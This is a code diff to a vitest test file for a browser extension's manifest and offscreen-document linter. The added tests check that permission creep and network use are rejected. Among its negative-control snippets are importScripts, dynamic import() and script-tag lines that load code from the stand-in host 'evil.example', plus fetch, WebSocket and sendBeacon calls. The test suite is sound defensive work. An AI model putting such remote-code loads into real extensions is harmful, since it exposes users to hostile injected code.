@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { lintManifest } from "./manifest-lint.ts";
+import { lintManifest, lintOffscreen, lintOffscreenDocument } from "./manifest-lint.ts";
 import { BUDGET_GZ_BYTES, evaluateSize } from "./size-gate.ts";
 
 const GOOD_BUNDLE =
@@ -19,13 +19,21 @@ describe("lintManifest", () => {
   });
   it.each([
     ["permissions (extra tabs)", { ...good, permissions: ["offscreen", "tabs"] }, "permissions must be exactly"],
-    ["permissions (extra scripting)", { ...good, permissions: ["offscreen", "scripting"] }, "permissions must be exactly"],
+    [
+      "permissions (extra scripting)",
+      { ...good, permissions: ["offscreen", "scripting"] },
+      "permissions must be exactly",
+    ],
     ["permissions (extra storage)", { ...good, permissions: ["offscreen", "storage"] }, "permissions must be exactly"],
     ["permissions (offscreen missing)", { ...good, permissions: [] }, "permissions must be exactly"],
     ["permissions (absent)", { ...good, permissions: undefined }, "permissions must be exactly"],
     ["permissions (not an array)", { ...good, permissions: "offscreen" }, "permissions must be exactly"],
     ["host_permissions (wildcard)", { ...good, host_permissions: ["https://*/*"] }, "host_permissions must be exactly"],
-    ["host_permissions (<all_urls>)", { ...good, host_permissions: ["<all_urls>"] }, "host_permissions must be exactly"],
+    [
+      "host_permissions (<all_urls>)",
+      { ...good, host_permissions: ["<all_urls>"] },
+      "host_permissions must be exactly",
+    ],
     [
       "host_permissions (http)",
       { ...good, host_permissions: ["http://codeload.github.com/*"] },
@@ -167,5 +175,44 @@ describe("evaluateSize", () => {
   it("sums css as well as js", () => {
     const m = { content_scripts: [{ matches: [], js: ["a.js"], css: ["a.css"] }] };
     expect(evaluateSize(m, () => 100).totalGz).toBe(200);
+  });
+});
+
+describe("lintOffscreen (network ban)", () => {
+  const html = '<!doctype html><script type="module" src="/chunks/offscreen-abc.js"></script>';
+  const lintDoc = (js: string, doc = html) => lintOffscreenDocument(doc, () => js);
+  it("accepts an inert document and bundle", () => {
+    expect(lintDoc("var a=1;")).toEqual([]);
+    expect(lintOffscreen("export{};")).toEqual([]);
+  });
+  it.each([
+    ["fetch", "fetch('https://codeload.github.com/x')"],
+    ["globalThis.fetch", "globalThis.fetch(u)"],
+    ["XMLHttpRequest", "new XMLHttpRequest()"],
+    ["WebSocket", "new WebSocket('wss://x')"],
+    ["EventSource", "new EventSource('/e')"],
+    ["sendBeacon", "navigator.sendBeacon('x')"],
+    ["importScripts remote", "importScripts('https://evil.example/a.js')"],
+    ["importScripts protocol-relative", "importScripts('//evil.example/a.js')"],
+    ["importScripts non-literal", "importScripts(u)"],
+    ["import() remote", "import('https://evil.example/a.js')"],
+    ["eval", "eval('1')"],
+  ])("rejects %s in the offscreen bundle (negative control)", (_n, snippet) => {
+    expect(lintDoc(`var a=1;${snippet}`).length).toBeGreaterThan(0);
+  });
+  it("allows importScripts of a local literal file", () => {
+    expect(lintOffscreen("importScripts('analyzer-worker.js')")).toEqual([]);
+  });
+  it("rejects node: and typescript-free residue rules like other bundles", () => {
+    expect(lintDoc('import x from "node:fs"').join()).toContain("node: module");
+  });
+  it("rejects an inline script, a remote script, a missing script and an unreadable one", () => {
+    expect(lintDoc("", "<script>1</script>").join()).toContain("inline script");
+    expect(lintDoc("", '<script src="https://evil.example/a.js"></script>').join()).toContain("remote script");
+    expect(lintDoc("", "<html></html>").join()).toContain("references no script");
+    const unreadable = lintOffscreenDocument(html, () => {
+      throw new Error("ENOENT");
+    });
+    expect(unreadable.join()).toContain("cannot read offscreen script");
   });
 });
